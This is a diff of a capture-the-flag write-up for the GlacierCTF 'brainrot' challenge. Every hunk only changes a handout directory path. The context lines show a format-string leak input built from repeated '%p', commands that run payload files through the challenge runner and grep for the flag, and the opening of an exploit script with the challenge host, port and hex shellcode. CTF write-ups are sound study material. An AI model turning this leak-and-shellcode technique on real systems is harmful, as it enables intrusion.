@@ -26,7 +26,7 @@ Brainfuck program + attacker-controlled input
 
 ### Handout and execution environment
 
-I unpacked the handout under `/root/fork3/brainrot/brainrot/handout` and ran my local tests with `./run.sh`. I used this Brainfuck program:
+I unpacked the handout under `/root/fork3/brainrot/handout` and ran my local tests with `./run.sh`. I used this Brainfuck program:
 
 ```brainfuck
 ,[.,]
@@ -54,7 +54,7 @@ Path('/tmp/brainrot-leak').write_bytes(b',[.,]\n' + b'%p|' * 11 + b'\n')
 I ran it with:
 
 ```bash
-cd /root/fork3/brainrot/brainrot/handout
+cd /root/fork3/brainrot/handout
 timeout 30s ./run.sh /tmp/brainrot-leak 2>&1 | grep -a 'Syscall::write:'
 ```
 
@@ -116,7 +116,7 @@ I checked the shellcode for `0x00`, `0x0a`, and `0x25` (NUL, newline, and `%`), 
 I saved the assembled payload as `/tmp/brainrot-exp` and tested it with the supplied runner:
 
 ```bash
-cd /root/fork3/brainrot/brainrot/handout
+cd /root/fork3/brainrot/handout
 timeout 25s ./run.sh /tmp/brainrot-exp > /tmp/brainrot-exp.log 2>&1
 grep -aE 'Syscall::write:|Syscall [345] called|gctf\{' /tmp/brainrot-exp.log | tail -20
 ```
@@ -159,7 +159,7 @@ from pathlib import Path
 
 HOST = "challs.glacierctf.com"
 PORT = 13370
-HANDOUT = Path("/root/fork3/brainrot/brainrot/handout")
+HANDOUT = Path("/root/fork3/brainrot/handout")
 
 SHELLCODE = bytes.fromhex("""
 31 c0 b0 67 50
